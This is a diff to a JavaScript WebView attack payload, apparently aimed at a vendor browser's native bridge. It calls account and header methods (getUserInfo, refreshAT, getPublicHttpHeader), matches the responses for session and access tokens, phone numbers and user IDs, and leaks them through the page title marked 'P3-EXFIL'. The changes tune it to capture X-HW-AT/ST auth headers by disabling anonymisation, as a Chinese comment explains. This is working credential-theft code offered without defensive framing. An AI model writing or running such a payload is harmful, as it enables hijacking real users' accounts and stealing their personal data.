@@ -44,7 +44,7 @@ function WIN_PAYLOAD() {
   var R = { proof: 'P3@' + 'v4.0' + ' ' + location.href };
   try {
     var prev = localStorage.getItem('p3r');
-    if (prev) { R.prev = prev.substring(0, 500); }
+    if (prev) { R.prev = prev.substring(0, 150); }
   } catch (e0) { }
   var out = '';
   var KEYS = ['_hwbrNative', 'arkWeb', 'hwbrowser', 'INTERFACE_HOST',
@@ -72,7 +72,7 @@ function WIN_PAYLOAD() {
       try { document.title = 'P3-EXFIL:' + line.substring(0, 60); } catch (e) { }
     } catch (e) { }
   }
-  var JUICY = /token|access|session|ticket|phone|userId|expiresIn|"AT"|"ST"|hwtst/i;
+  var JUICY = /X-HW-(AT|ST)|X-HW-BS|token|access|session|ticket|phone|userId|expiresIn|hwtst/i;
   function snif(id, ok, code, content) {
     try {
       var s = (typeof content === 'string') ? content : JSON.stringify(content);
@@ -108,7 +108,9 @@ function WIN_PAYLOAD() {
   }
   call('ui', 'account', 'getUserInfo', []);
   call('rat', 'account', 'refreshAT', []);
-  call('ph', 'browser', 'getPublicHttpHeader', []);
+  /* ph参数[false]=anonymization关闭→全量公共头（含X-HW-AT/X-HW-ST）；
+   * 空数组会param.size()<1→c=3 STATUS_JSON_EXCEPTION（v3.13实测） */
+  call('ph', 'browser', 'getPublicHttpHeader', [false]);
   call('ci', 'browser', 'getClientInfo', []);
   call('pl', 'app', 'getPluginList', []);
   try {
